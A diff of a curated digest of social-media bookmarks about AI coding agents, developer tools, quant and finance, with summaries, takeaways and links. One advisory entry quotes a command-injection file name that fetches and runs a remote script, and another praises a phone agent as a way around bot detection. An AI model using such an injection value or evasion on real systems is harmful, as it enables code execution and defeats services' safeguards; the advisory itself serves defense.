+- **[Ask an agent to find implicit state machines, map them and model them in TLA+: 10+ bugs found](https://x.com/azolotov/status/2125273542568853615)** ⭐  
+  `Anton Zolotov` · `2026-11-24` · `22 replies · 28 reposts · 717 likes · 1,657 bookmarks · …`
+  - **Essence:** Anton Zolotov heard Tobi Lütke suggest this on a podcast with David Senra. Ask AI to find the implicit state machines in a codebase, map the states and transitions and build a TLA model to find bugs. Anton asked an agent to fetch the episode and turn that part into a skill. The skill found more than 10 bugs. The codebase has over 3,000 commits, AI wrote it from the start, and agentic review checks each change. He says the skill found bugs that the AI review had not found. When readers asked for the skill, he gave the prompt that he sent to the agent while he washed dishes: download the episode, transcribe it, find the section, turn it into a skill and try it on 3 repos. Replies doubt the …
+  - **Takeaway:** The method is cheap to copy: make the agent build the skill from the source talk. Compare it with a plain bug-hunt prompt to see the real gain.
+  - **Try it:** [youtu.be/w0oOxs0WKNk?t=2557](https://youtu.be/w0oOxs0WKNk?t=2557)
+  - 🏷 tla-plus, state-machines, skills, bug-finding, agents
+- **[Manina: an agent that uses a real iPhone through an ESP32 keyboard and mouse (open source)](https://x.com/iamhenryyuan/status/2126919693122617661)** ⭐  
+  `Henry` · `2026-11-29` · `2 replies · 8 reposts · 110 likes · 252 bookmarks · 5,090 …`
+  - **Essence:** Henry replies in a thread about browser agents. He says to skip the browser. His agent runs on a real iPhone with its real apps, so nothing needs a disguise. A small ESP32 board works as the keyboard and mouse. It runs on a 4B model that he trained himself, mixed with frontier models. The bookmarked follow-up gives the links: the open-source repo onehumanbeing/esp32-iphone-agent and the TestFlight page at manina.ai. He says the project has 5,400+ stars and 2,100+ beta testers. In a reply, he says Android is also supported but not open source yet, and that he focuses on iOS now. The thread has no other replies in the capture.
+  - **Takeaway:** A hardware route around bot detection: the agent acts as a human on a real device. Read the repo for the exact ESP32 setup.
+  - **Try it:** [github.com/onehumanbeing/esp32-iphone-agent](https://github.com/onehumanbeing/esp32-iphone-agent) · [manina.ai](https://manina.ai/)
+  - 🏷 phone-agent, esp32, ios, hardware, open-source
+- **[Opus Creates: a prompt that makes a coding agent produce a 55-second film about itself in pure code](https://x.com/RezAIT00/status/2125767279900328055)**  
+  `Rez` · `2026-11-26` · `3 replies · 60 likes · 100 bookmarks · 7,840 views`
+  - **Essence:** Rez posts an earlier clip, 'Opus Creates'. He says it is the latest routed Opus checkpoint, called Opus 5.6 (next) in the post. He says it is not Fable 5.5 or a video model. He says it took Opus 2 hours. The bookmarked follow-up gives the prompt in his GitHub repo, RezAIT00/agent-demos. The README says the prompt asks an agent for a 55-second film in one unbroken shot. A storm sea turns into a stained-glass cathedral, then a city, then a galaxy, then a blinking cursor that types 'I'm Opus. What should we make?' The agent must make picture, models, lettering, music and sound in code. It cannot use image, video, audio or font files, or network requests. Each run delivers a self-contained …
+  - **Takeaway:** A reusable stress test for coding agents, and a template for code-made video. The 'Opus 5.6' claim is not confirmed.
+  - **Try it:** [github.com/RezAIT00/agent-demos/tree/main/prompts/cr …](https://github.com/RezAIT00/agent-demos/tree/main/prompts/creates-everything)
+  - 🏷 opus, video, prompts, generative-art, agent-demos
 - **[Cut Claude Code / Cursor token usage ~60% with a small CLI tool](https://www.linkedin.com/feed/update/urn:li:activity:7462777658507051010)**  
   `Daniel Engelhardt` · `2026-05-20` · `♥94 · 37 comments · 5 reposts`
   - **Essence:** Daniel shares that a small open-source CLI (rtk), which rewrites bash commands into compact output before execution, cut his team's Claude Code and Cursor token usage by roughly 60%, and describes his own counter-analysis: a local audit skill over his session logs found about 28% of spend was cuttable, but rtk's output compression covered under 1% of his bill because almost all the money sat in bloated context — sessions crossing 200k into the 2x pricing tier, plus skills and plugins riding along on every request that were never called. He concludes output compression and context hygiene are different layers that stack, and thanks whoever pointed him at the tool. The comment thread is a …
   - **Takeaway:** Counterintuitive cost data for AI-coding teams: output compression was <1% of the bill, while idle context (200k sessions, unused skills) was the real leak.
-  - **Try it:** [github.com/rtk-ai/rtk](https://github.com/rtk-ai/rtk) · [github.com/professorpalmer/Puppetmaster](https://github.com/professorpalmer/Puppetmaster) · [analyzer.spec-kitty.ai](https://analyzer.spec-kitty.ai/)
+  - **Try it:** [github.com/rtk-ai/rtk](https://github.com/rtk-ai/rtk) · [github.com/professorpalmer/Puppetmaster](https://github.com/professorpalmer/Puppetmaster)
   - 🏷 claude-code, token-cost, ai-tooling, llm-ops, context-window
 - **[Academic Research Skills: a 52K-star Claude Code suite for the whole research pipeline](https://www.reddit.com/r/BestGitHubRepos/comments/1x8vqkc/academic_research_skills_a_comprehensive_suite_of/)** ⭐  
   `u/Artilas_Digital` · `2026-10-18` · `↑234 · 0 comments`
@@ -778,9 +872,9 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
 
 <a id="dev-tools-productivity"></a>
 
-## Dev Tools & Productivity (116)
+## Dev Tools & Productivity (130)
 
-<details><summary><b>Show 116 entries</b> — IDEs, developer utilities, open-source libraries, CLI tools, workflows, editor/tool releases, dev infrastructure</summary>
+<details><summary><b>Show 130 entries</b> — IDEs, developer utilities, open-source libraries, CLI tools, workflows, editor/tool releases, dev infrastructure</summary>
 
 - **[pnpm asks your coding agent to fix its 629 open issues](https://x.com/pnpmjs/status/2103438679478010198)**  
   `pnpm` · `2026-09-25` · `33 replies · 60 reposts · 567 likes · 61.7K views · 266 …`
@@ -953,9 +1047,9 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
   - 🏷 api, side projects, openweathermap, spotify, twilio
 - **[25 killer APIs for your next web development project](https://x.com/mdjunaidap/status/1567750309736243200)** ⭐  
   `Mohammed Junaid` · `2022-09-08` · `67 replies · 1.5K likes`
-  - **Essence:** OP's thread of 25 APIs for web projects, opening with real-time and historical world weather data, a COVID-19 API, Faker API for test data, WordsAPI, the Clash Royale developer API, a QR code API, a free sentiment-analysis API, a multi-domain URL shortener, Fake REST API for mock backends, and an email validation and verification JSON API. No reply digest was captured beyond 16 conversation tweets.
+  - **Essence:** OP's thread of 25 APIs for web projects, opening with real-time and historical world weather data, a COVID-19 API, Faker API for test data, WordsAPI, the Clash Royale developer API, a QR code API, a free sentiment-analysis API (its Heroku host is gone), a multi-domain URL shortener, Fake REST API for mock backends, and an email validation and verification JSON API. No reply digest was captured beyond 16 conversation tweets.
   - **Takeaway:** Free API grab-bag for hackathons and demos - several are still live years later.
-  - **Try it:** [http://fakerapi.it/en](http://fakerapi.it/en/) · [http://wordsapi.com](http://wordsapi.com) · [http://developer.clashroyale.com/#](http://developer.clashroyale.com/#/) · [http://sentim-api.herokuapp.com](http://sentim-api.herokuapp.com)
+  - **Try it:** [http://fakerapi.it/en](http://fakerapi.it/en/) · [http://wordsapi.com](http://wordsapi.com) · [http://developer.clashroyale.com/#](http://developer.clashroyale.com/#/) · [http://microenv.com](http://microenv.com)
   - 🏷 api, web development, free tools, hacking resources
 - **[filmot.com: search any channel's entire YouTube transcripts](https://x.com/MKBHD/status/1535254469713305603)** ⭐  
   `Marques Brownlee` · `2022-06-10` · `104 replies · 7.9K likes`
@@ -976,9 +1070,9 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
   - 🏷 cloudflare, email routing, custom domain, frugality, self hosting
 - **[check-if-email-exists: verify emails without sending mail](https://x.com/tom_doerr/status/2018349566802743552)** ⭐  
   `Tom Dörr` · `2026-02-02` · `26 replies · 1.6K likes · 141.6K views`
-  - **Essence:** OP shares the open-source reacherhq/check-if-email-exists repository for verifying email addresses without sending messages. The replies turn it into a technical review: one corrects the claim - the code does open an SMTP connection, citing core/src/smtp/verif_method.rs - another warns ISPs will likely block your IPs for those requests, a reader offers a deployed instance to try, and others praise it for pre-send validation in registration flows, cleaning lists before campaigns and cutting cold-outreach bounces, while noting SMTP verification is increasingly blocked and an HTTPS backend approach is clutch.
+  - **Essence:** OP shares the open-source reacherhq/check-if-email-exists repository for verifying email addresses without sending messages. The replies turn it into a technical review: one corrects the claim - the code does open an SMTP connection, citing core/src/smtp/verif_method.rs - another warns ISPs will likely block your IPs for those requests, a reader offers a deployed instance to try (its certificate is now invalid), and others praise it for pre-send validation in registration flows, cleaning lists before campaigns and cutting cold-outreach bounces, while noting SMTP verification is increasingly blocked and an HTTPS backend approach is clutch.
   - **Takeaway:** Useful OSS email-validation library - read the SMTP/IP-blocking caveats before relying on it.
-  - **Try it:** [github.com/reacherhq/check-if-email-exists](https://github.com/reacherhq/check-if-email-exists) · [mailscan-vxd1.dartup.dev](https://mailscan-vxd1.dartup.dev)
+  - **Try it:** [github.com/reacherhq/check-if-email-exists](https://github.com/reacherhq/check-if-email-exists)
   - 🏷 email validation, open source, cold outreach, deliverability, library
 - **[Idea: a bot that hunts API keys leaked by vibe-coded apps](https://x.com/PopPunkOnChain/status/2009254075670393069)**  
   `Pop Punk 🇺🇸` · `2026-01-08` · `3 replies · 183 likes · 20.8K views`
@@ -1164,7 +1258,7 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
 - **[mcp-ffmpeg and other MCP servers pass file names into a shell: no patch yet](https://x.com/jcinjpn/status/2116194202967224345)** ⭐  
   `Jon（ジョン）` · `2026-10-30` · `12 replies · 8 reposts · 131 likes · 204 bookmarks · 14.6K …`
   - **Essence:** Jon warns that mcp-ffmpeg version 1.0.5 and below builds a shell command from the video path. A file named like clip$(curl pwnd.sh|sh).mp4, from a bad repo or readme, can run the attacker's script when the agent resizes the file. He says there is no patch and that other MCP servers are affected. The fix for tool authors: pass arguments as an array, never use shell=True, and treat every tool argument as user input. His thread links the write-up on theinjection.dev. That write-up was checked on 6 Nov 2026: VulnCheck published nine MCP-server advisories on 27 Oct 2026 (including Kali-GPT, mcp-ffmpeg, esp-mcp and the sf-mcp and ai-sdlc tools), eight are OS command injection rated CVSS 7.3 to …
-  - **Takeaway:** If you gave an agent mcp-ffmpeg or a similar CLI-wrapping MCP server, check your config and sandbox it. No fixed release existed on 18 Nov.
+  - **Takeaway:** If you gave an agent mcp-ffmpeg or a similar CLI-wrapping MCP server, check your config and sandbox it. No fixed release existed on 10 Dec.
   - **Try it:** [theinjection.dev/items/vulncheck-mcp-tool-parameter …](https://theinjection.dev/items/vulncheck-mcp-tool-parameter-command-injection/)
   - 🏷 mcp, security, command-injection, ffmpeg, sandbox
 - **[agent-desktop: accessibility-tree computer use for agents on macOS, Windows and Linux](https://x.com/mdlahfir/status/2116316228046500348)** 🎬 ⭐  
@@ -1347,7 +1441,7 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
   - 🏷 skills, tests, ai-slop, claude-code, mutation-testing
 - **[Browser Use 1.0.0: the library drops 90% of its code and runs a Python REPL on raw CDP](https://x.com/browser_use/status/2119983662162952278)** ⭐  
   `Browser Use` · `2026-11-10` · `50 replies · 105 reposts · 1.2K likes · 1.2K bookmarks · …`
-  - **Essence:** Browser Use releases 1.0.0 with the line that CDP is all you need. The team deleted about 90% of the old library, because a fixed state and action space makes agents worse. Now the agent writes a Python REPL on raw CDP. The post claims the same models do up to 50% better, 2 to 5x cheaper and 2 to 3x faster, and calls it a state-of-the-art web agent. The team will ship fast and asks users to pin the version with ==. A thread reply says the team is 5 people. Replies ask how it relates to browse harness, how it gates high-impact actions such as purchases, whether it is just code mode, and one says the team tried this a year and a half ago.
+  - **Essence:** Browser Use releases 1.0.0 with the line that CDP is all you need. The team deleted about 90% of the old library, because a fixed state and action space makes agents worse. Now the agent writes a Python REPL on raw CDP. The post claims the same models do up to 50% better, 2 to 5x cheaper and 2 to 3x faster, and calls it a state-of-the-art web agent. The team will ship fast and asks users to pin the version with ==. A thread reply says the team is 5 people. Replies ask how it relates to browse harness, how it gates high-impact actions such as purchases, whether it is just code mode, and one says the team tried this a year and a half ago. Version 1.0.12 was out by 8 Dec 2026.
   - **Takeaway:** This is a breaking rewrite. Pin the exact version before you upgrade, and check how your agent gates purchases.
   - **Try it:** [github.com/browser-use/browser-use/releases/tag/1.0. …](https://github.com/browser-use/browser-use/releases/tag/1.0.0)
   - 🏷 browser-use, cdp, web-agents, python, release
@@ -1429,6 +1523,88 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
   - **Takeaway:** Local, low-memory scraping for agents from a known vendor. Test JavaScript rendering before you rely on it.
   - **Try it:** [github.com/firecrawl/firecrawl](https://github.com/firecrawl/firecrawl) · [docs.firecrawl.dev/quickstarts/firecrawl-local](https://docs.firecrawl.dev/quickstarts/firecrawl-local)
   - 🏷 scraping, rust, mcp, open-source, agents
+- **[OpenQodex: open-source AI code review that runs on your own Claude Code or Codex plan](https://x.com/siddhantmohan1/status/2130328936668373463)**  
+  `Siddhant Mohan` · `2026-12-08` · `1 reply · 4 bookmarks · 461 views`
+  - **Essence:** Hammad says his team wants to sign with a code review bot. They already tried Greptile and CodeRabbit. Siddhant Mohan replies and suggests an open-source option first. He built OpenQodex and says so in the reply. It is free under Apache-2.0 and runs reviews on your own Claude Code or Codex plan, so there is no per-review contract. The GitHub page says a separate reviewer checks your change before you push, in Claude Code, Codex, Cursor, Cline and Goose. A GitHub Action also reviews pull requests in your own CI. You can host it yourself, and it has no server of its own. In a follow-up, the author asks Hammad to run it on the same PRs that Greptile and CodeRabbit saw. He asks Hammad to report …
+  - **Takeaway:** A free alternative to paid code review bots. This is a self-promotion reply, so test it on your own PRs before you trust it.
+  - **Try it:** [github.com/openqodex/openqodex](https://github.com/openqodex/openqodex)
+  - 🏷 code-review, open-source, claude-code, codex, github-action
+- **[freeapi.so: free Reddit, TikTok and YouTube data APIs for agents (Monid)](https://x.com/alaymanguy/status/2130192514326163515)**  
+  `Aniket Pawar` · `2026-12-08` · `12 replies · 19 reposts · 208 likes · 499 bookmarks · 26K …`
+  - **Essence:** Aniket Pawar posts freeapi.so with hype lines such as 'thank me later' and 'this is free'. The site is the Free Social API from Monid. It gives an agent Reddit search, subreddit posts, post, comment and user calls. It also gives TikTok search, profile, video, comment and transcript calls, and YouTube search and video calls. Each call lists a small price, such as $0.0003, and shows $0.00 as the cost. One key replaces many sign-ups. A setup line tells the agent to read monid.ai/SKILL.md first. Replies doubt the claim. One reader asks what is free about it. Another jokes that his wallet said thank you. A third reader copies the post for his own tools. One reply is a hiring ad.
+  - **Takeaway:** A free data layer for agents that need social content. Read the terms for rate limits before you build on it.
+  - **Try it:** [freeapi.so](https://freeapi.so/) · [monid.ai/SKILL.md](https://monid.ai/SKILL.md)
+  - 🏷 free-api, reddit, tiktok, youtube, monid, agents
+- **[Zed's Delta: review and merge code inside agent threads instead of pull requests](https://x.com/zeddotdev/status/2130377751869739132)** ⭐  
+  `Zed` · `2026-12-08` · `14 replies · 57 reposts · 1,123 likes · 954 bookmarks · …`
+  - **Essence:** Zed quotes ThePrimeagen, who wrote 'there are no PRs in the future'. Zed answers that there are no PRs in the present and links Richard Feldman's blog post 'Pull Requests: The Good Parts' (8 Dec 2026). The post describes the Delta workflow. A developer does not push a branch and switch to a browser to answer comments. The developer @-mentions a teammate in the agent thread. The teammate asks the agent how the work functions and gets answers without the author. The team merges after automated checks pass. Agents can resolve merge conflicts if they have enough context. A follow-up links Delta, the new agentic development environment from Zed. Replies push back. One says it works only in …
+  - **Takeaway:** Delta aims to drop the PR ceremony and keep two good parts: team discussion and checked merges. Read the blog for the full flow.
+  - **Try it:** [delta.dev/blog/pull-requests-the-good-parts](https://delta.dev/blog/pull-requests-the-good-parts) · [delta.dev](https://delta.dev/)
+  - 🏷 zed, delta, pull-requests, agents, code-review
+- **[59 custom lint rules that make an agent-written codebase enforce its own architecture](https://x.com/0xRajat/status/2130248604271161623)** ⭐  
+  `Rajat Gupta` · `2026-12-08` · `56 replies · 30 reposts · 638 likes · 1,346 bookmarks · …`
+  - **Essence:** Rajat Gupta says custom lint rules are one of the best ways to scale code quality with coding agents. He lists 59 rules in seven groups. Architecture: no business logic in controllers, no circular dependencies, no cross-layer imports. Database and performance: no queries in loops, no select *, pagination, no unbounded promise concurrency. Security: authorization middleware, schema validation at API boundaries, no secrets in code. Reliability: no empty catch blocks, idempotency keys for payments, structured logging. Design: no arbitrary Tailwind values, accessible labels. Code quality: no ts-ignore, no skipped tests without an issue, branded IDs. AI applications: no LLM calls outside a …
+  - **Takeaway:** A ready checklist of enforceable rules for agent-heavy repos. Pick the rules that match your stack and write them as custom lint checks.
+  - 🏷 lint-rules, eslint, agents, code-quality, architecture
+- **[Slackboard: a Slack-style channel and thread client for any Vercel Board](https://x.com/mylesndav/status/2129286770781290752)**  
+  `Tochi` · `2026-12-05` · `17 likes · 52 bookmarks · 1,522 views`
+  - **Essence:** Tochi tried Vercel Board and built a Slack-like interface for it, because everyone already knows how to use Slack. He says that an interface that looks, feels and works like Slack is just Slack. The bookmarked post has no text. It shows only the GitHub card for mylesndavid/slackboard. The repo describes Slackboard as a Slack-style channel-and-thread client for any vercel/board. The post has no replies in the capture and only 52 bookmarks. Read X-446 for the Vercel Board itself.
+  - **Takeaway:** A small front end that gives Vercel Board a familiar chat layout. Useful if your team wants agent threads in a Slack-like view.
+  - **Try it:** [github.com/mylesndavid/slackboard](https://github.com/mylesndavid/slackboard)
+  - 🏷 vercel-board, slack, agents, client, open-source
+- **[hookc: one C binary cuts Claude Code hook time from 251 ms to 4 ms](https://x.com/dreamyskyline/status/2128539761963098374)** ⭐  
+  `A` · `2026-12-03` · `35 replies · 67 reposts · 1,684 likes · 2,700 bookmarks · …`
+  - **Essence:** The post says you can save about 250 ms on each Claude Code bash call. Replace the Python PreToolUse and PostToolUse hooks with one compiled C binary: 251 ms falls to 4 ms on Linux and 2.3 ms on Mac, with the same safety checks. Three more fixes did the rest. Split the session-start checks onto a small cache (5.3 s to 220 ms). Use VACUUM INTO and zstd for SQLite backups, and gate parallel builds on Linux CPU pressure (PSI above 40%). Strip boilerplate from subagent worktree CLAUDE.md files (15.7 KB to 195 B). The self-thread publishes the repo, hookc. It works with your current hooks and gives a bench for settings.json. The GitHub page calls it a native gate that skips the real hook when a …
+  - **Takeaway:** Hook start-up time adds up over thousands of tool calls. Measure your own hooks first, then try the gate.
+  - **Try it:** [github.com/abhaymettu/hookc](https://github.com/abhaymettu/hookc) · [code.claude.com/docs/en/hooks](https://code.claude.com/docs/en/hooks)
+  - 🏷 claude-code, hooks, performance, c, sqlite
+- **[Forma (now Sculta): a Rust rewrite of Blender modeling for agents, about 1.7 MB and 77x faster](https://x.com/WrongNebula/status/2128203228391395390)** 🎬 ⭐  
+  `꙲` · `2026-12-02` · `329 replies · 966 reposts · 8,809 likes · 12.6K bookmarks · …`
+  - **Essence:** WrongNebula says he rewrote Blender in Rust at 1.1 MB, 800x smaller. He claims it is 77x faster, uses 100x less RAM and saves up to 15.5x tokens. Agents made it for agents. It is open source and includes a skill.md. In the thread, he says it covers modeling only and that a headless rendering rewrite comes next. A demo used Forma and Gemini 4 Neon (medium) for $1.54 (2,051,709 tokens) in 9 minutes. He estimates savings of $3.76 against Blender MCP or CLI. The repo README now names the tool Sculta. It lists about 1.7 MB native and a cold start of 15.3 ms against 1,306.8 ms for headless Blender. These are the author's own benchmarks. Ryan Florence's agent tried it in a game and said to keep …
+  - **Takeaway:** A narrow tool, not a Blender replacement. It suits agents that build simple hard-surface props with few tokens.
+  - **Try it:** [github.com/wrong-nebula/forma](https://github.com/wrong-nebula/forma)
+  - 🏷 blender, rust, 3d, agents, mcp
+- **[Ready Board: a macOS menu bar app that shows which of your PRs can be merged](https://x.com/th_clarence/status/2128067868655050828)** 🎬  
+  `Clarence` · `2026-12-02` · `8 replies · 1 repost · 47 likes · 21 bookmarks · 2,222 views`
+  - **Essence:** Clarence made a menu bar app that shows which of his pull requests are ready to merge. It is open source. He says you can fork it and send it to your agent to customize it. The GitHub README says a Cloudflare Worker rebuilds the board on each GitHub pull request, review or check event, and once each minute. The menu bar app and a web page read that board. Fixed rules sort the PRs, with no AI. The tabs are Ready, Share, Pre-check and Drafts, and they handle Devin PRs as well. The replies add no detail. Two replies are unrelated posts.
+  - **Takeaway:** A small, rule-based board for review status. Fork it if you want a merge queue in your menu bar.
+  - **Try it:** [github.com/theodorusclarence/readyboard](https://github.com/theodorusclarence/readyboard)
+  - 🏷 menu-bar, pull-requests, cloudflare-workers, github, macos
+- **[setup-eatmydata: one GitHub Actions line that makes fsync a no-op for faster database tests](https://x.com/DanielLockyer/status/2128085519448117722)**  
+  `Daniel Lockyer` · `2026-12-02` · `13 replies · 7 reposts · 135 likes · 204 bookmarks · 20.2K …`
+  - **Essence:** Daniel Lockyer releases setup-eatmydata, a one-line speedup for write-heavy GitHub Actions jobs. The action installs eatmydata and makes fsync() and related calls no-ops for the rest of the job. You lose durability, but CI runners are thrown away. He claims SQLite inserts are 7x faster, MySQL 3x and Postgres migrations 2x. The README has three scopes: env sets LD_PRELOAD for later steps, system writes /etc/ld.so.preload and outlives the job on self-hosted runners, and none only installs it. Replies warn about limits. One says it hides durability bugs and fsync error handling. Another asks about tests that kill the database in the middle of a write. The author says not to use it for that …
+  - **Takeaway:** Use it on throwaway CI jobs with slow database tests. Do not use it on jobs that test crash recovery or durability.
+  - **Try it:** [github.com/lockyer-labs/setup-eatmydata](https://github.com/lockyer-labs/setup-eatmydata)
+  - 🏷 github-actions, ci, fsync, sqlite, postgres
+- **[ane-native: run models on the Apple Neural Engine from C and C++, 43% faster than CoreML](https://x.com/paoloanzn/status/2127807913230209418)** 🎬 ⭐  
+  `Paolo` · `2026-12-01` · `50 replies · 153 reposts · 1,583 likes · 1,152 bookmarks · …`
+  - **Essence:** Paolo open sources ane-native. He says the work of gpt-6.2 astra fully unlocked the Apple Neural Engine. You can run model inference on it from C and C++ code without Apple's CoreML framework. He claims it is 43% faster than the same implementation on CoreML. He says the team reverse-engineered the full undocumented ANE system API into a library. In the thread, he says you do not run LLMs on it, because the ANE is made for efficient inference of small models. He also built a scratch research compiler for it. Replies add work. One reader builds a verified optimizing compiler for the ANE (aurora-silicon/vane). Another added speech transcription in a pull request. Two readers ask if it is …
+  - **Takeaway:** A direct path to the ANE for small models. It uses undocumented APIs, so expect breaks on OS updates and check the terms.
+  - **Try it:** [github.com/paoloanzn/ane-native](https://github.com/paoloanzn/ane-native) · [github.com/aurora-silicon/vane](https://github.com/aurora-silicon/vane)
+  - 🏷 apple-neural-engine, reverse-engineering, coreml, c, on-device-ai
+- **[Warp open-sources /merge-risk: score a PR on alignment, impact, verification, rollback cost and …](https://x.com/BHolmesDev/status/2126300774732906839)**  
+  `Ben Holmes` · `2026-11-27` · `19 replies · 22 reposts · 512 likes · 1,051 bookmarks · …`
+  - **Essence:** Ben Holmes (Warp) open-sources /merge-risk and quotes sathvik, who describes the idea. Use a risk analysis on every PR to decide how deeply to read it, instead of a normal review. The warp.dev page says to run the skill on any pull request to rate alignment, impact, verification, rollback cost and error detection. The page shows results such as 'Alignment good: matches the issue and PR description.' In the thread, Ben says the skill is about two weeks old. He says it cites Matt Pocock's PR skill as inspiration, mainly for blast radius. A reader asks why the skill metadata names Matt Pocock as the author. Others like it. One says merge risk is the sort order that review queues need. One …
+  - **Takeaway:** A reusable way to rank PRs by risk and focus review time. Try it with your review queue.
+  - **Try it:** [warp.dev/merge-risk](https://warp.dev/merge-risk)
+  - 🏷 merge-risk, code-review, skills, warp, pull-requests
+- **[rsrc: a CLI and agent skill that lets agents read X, Reddit, Hacker News, YouTube and more](https://x.com/samuelxzhang/status/2126342689159344501)** 🎬 ⭐  
+  `Samuel Zhang` · `2026-11-27` · `63 replies · 98 reposts · 1,634 likes · 2,391 bookmarks · …`
+  - **Essence:** Samuel Zhang introduces rsrc, a free and open-source CLI and agent skill. It lets agents read X, Reddit and five other sites that web search covers poorly. The README lists X, Reddit, Hacker News, YouTube and four more sources. Each command prints one JSON object with the text, author, date and engagement of each item. Install it with uv tool install research-sources. It needs Python 3.11 or newer and no API keys, but X search, Reddit search and TikTok need your own session. The README claims that most lookups take less than a second. It says rsrc is 2 to 12 times faster than Agent-Reach on X and Reddit. It also reports no false success in 264 test runs. Replies ask how it passes the X API …
+  - **Takeaway:** A handy research layer for agents. Use a spare account for the sources that need a session.
+  - **Try it:** [github.com/SamuelZ12/research-sources](https://github.com/SamuelZ12/research-sources)
+  - 🏷 agent-skill, cli, research, reddit, hacker-news
+- **[Kapso: WhatsApp numbers for agents with two commands (a paid ad from June)](https://x.com/kapso_com/status/2067287959615709213)**  
+  `Kapso` · `2026-06-17` · `186 replies · 309 reposts · 2,295 likes · 1,684 bookmarks · …`
+  - **Essence:** Kapso posted this ad on 17 Jun 2026. The link carries paid social tags. The text is: 'WhatsApp numbers for agents. npm install -g @kapso/cli, kapso setup. Done, your agent has WhatsApp.' The Kapso site says it is the fastest way to add official WhatsApp to a product. It lists a connection in 2 minutes, more than 60,000 developers, and routes for Codex, Claude Code, MCP and CLI. The ad reached 12.5M views. Replies praise the two-command setup. Two replies make the same complaint: the writer wants the agent to use his own WhatsApp, not a new number. One reader says another tool is better. Two replies are bot-style comments.
+  - **Takeaway:** A fast way to give an agent its own WhatsApp number. It is an ad, so check pricing and WhatsApp business rules first.
+  - **Try it:** [kapso.com](https://kapso.com/)
+  - 🏷 whatsapp, agents, cli, kapso, messaging
+- **[Axiomatic design check: ask an AI if a repo's design matrix is lower triangular](https://x.com/goldengrape/status/2125757143051809049)**  
+  `goldengrape` · `2026-11-26` · `57 replies · 90 reposts · 1,328 likes · 2,169 bookmarks · …`
+  - **Essence:** The goldengrape post (X translated it from Chinese) gives a quick coupling test. Give any open-source project link to ChatGPT or Gemini. Ask it to list the functional requirements and do an MIT Axiomatic Design analysis. Then ask whether the design matrix is lower triangular. Only a lower triangular or diagonal matrix is uncoupled. A strongly coupled project is like an old pirate ship that must turn the whole ship to fire a cannon. He says t3 code is a total mess. In the thread, a design matrix full of X marks killed his wish to refactor, so he will let an agent do it. A lower triangular result makes maintenance easy. A diagonal result lets you swap parts on the fly. Two readers ran the …
+  - **Takeaway:** A cheap architecture review you can run on any repo. The result is only as good as the model's analysis, so check the matrix yourself.
+  - 🏷 axiomatic-design, coupling, architecture, refactoring, code-review
 - **[I built Kal, an interpreted programming language from scratch!](https://www.reddit.com/r/IndiaTech/comments/1uf263n/i_built_kal_an_interpreted_programming_language/)**  
   `u/KILLinefficiency` · `2026-06-25` · `↑21 · 13 comments`
   - **Essence:** OP releases v0.1.0 of Kal, a lightweight interpreted language written from scratch in C++ with no third-party dependencies, GPL v3, mixing paradigms and embeddable into C++, Python and JavaScript; he ships a website and GitHub repo and asks for stars. Replies ask whether it was a team effort — OP says he's a solo dev and that this first release took four years with no libraries and no AI — plus what Kal is good for today (CLI tools and embedding) and what the long-term goal is (still being defined). Commenters are impressed by the codebase at a glance, with one reminiscing about dreaming of writing his own OS, and the thread's tone is supportive rather than critical.
@@ -2089,9 +2265,9 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
 
 <a id="quant-trading"></a>
 
-## Quant & Trading (22)
+## Quant & Trading (21)
 
-<details><summary><b>Show 22 entries</b> — Quant trading/research roles, HFT firms, trading competitions, market structure, quant interview prep, trading math</summary>
+<details><summary><b>Show 21 entries</b> — Quant trading/research roles, HFT firms, trading competitions, market structure, quant interview prep, trading math</summary>
 
 - **[Quant Memo: free quantitative-finance learning site enters beta](https://x.com/PriyanshuP1405/status/2091470216903692680)**  
   `Priyanshu Priyank` · `2026-08-23` · `10 replies · 10 reposts · 83 likes · 35.4K views · 95 …`
@@ -2156,11 +2332,6 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
   - **Essence:** OP shares Optiver's HFT screening round at an IIT - 80 questions in 8 minutes - and dares people to try it; his self-thread shows him challenging friends to solve it and posting his own score of 55. Replies report scores of 43, 57 and 74, one taking 8 minutes for a single question, others ask about format and cutoffs and leave answers in fractions, and one remarks 'there is a reason these HFTs pay in crores' while another credits mental-math practice apps.
   - **Takeaway:** Real quant-firm arithmetic screen with crowd-sourced scores - good calibration for OA prep.
   - 🏷 optiver, hft, quant interview, mental math, oa
-- **[Quant memo releases this Monday](https://x.com/PriyanshuP1405/status/2088155097687826723)**  
-  `Priyanshu Priyank` · `2026-08-14` · `8 replies · 101 likes · 6.3K views`
-  - **Essence:** OP announces that after long demand his 'Quant memo' will be released the coming Monday; no details about its contents appear in the capture. The replies are pure anticipation - 'peak incoming', 'looks very well made dude, great work', 'to the moon', 'finally', 'GGs', 'waiting' - with eight replies and no substantive discussion.
-  - **Takeaway:** Launch signal from an active quant-career account; follow for the actual memo drop.
-  - 🏷 quant, newsletter, launch, career content
 - **[Best thing I've read on prediction-market mathematics](https://x.com/PriyanshuP1405/status/2028670176301093085)**  
   `Priyanshu Priyank` · `2026-03-02` · `2 replies · 317 likes · 42.2K views`
   - **Essence:** OP calls a piece the best thing he has read on the mathematical implications for prediction markets, quote-tweeting Roan's breakdown of MIT's 20+ hour Financial Mathematics course and how each concept applies to trading prediction markets. His self-thread adds that this piece was neutrally biased and worth reading, and advises reading the actual maths papers and drawing your own conclusions because nearly all prediction-market resources carry a bias. Replies ask for other good links and agree.
@@ -2215,9 +2386,9 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
 
 <a id="personal-finance-money"></a>
 
-## Personal Finance & Money (10)
+## Personal Finance & Money (9)
 
-<details><summary><b>Show 10 entries</b> — Credit cards, loans, insurance, investing, stocks/gold/crypto money matters, taxes, frugality, income ideas</summary>
+<details><summary><b>Show 9 entries</b> — Credit cards, loans, insurance, investing, stocks/gold/crypto money matters, taxes, frugality, income ideas</summary>
 
 - **[InsiderWave: app that tracks politicians' financial disclosures](https://x.com/legen_eth/status/2057867757404688900)**  
   `legen` · `2026-05-22` · `12 replies · 16 reposts · 215 likes · 58.9K views · 739 …`
@@ -2255,11 +2426,6 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
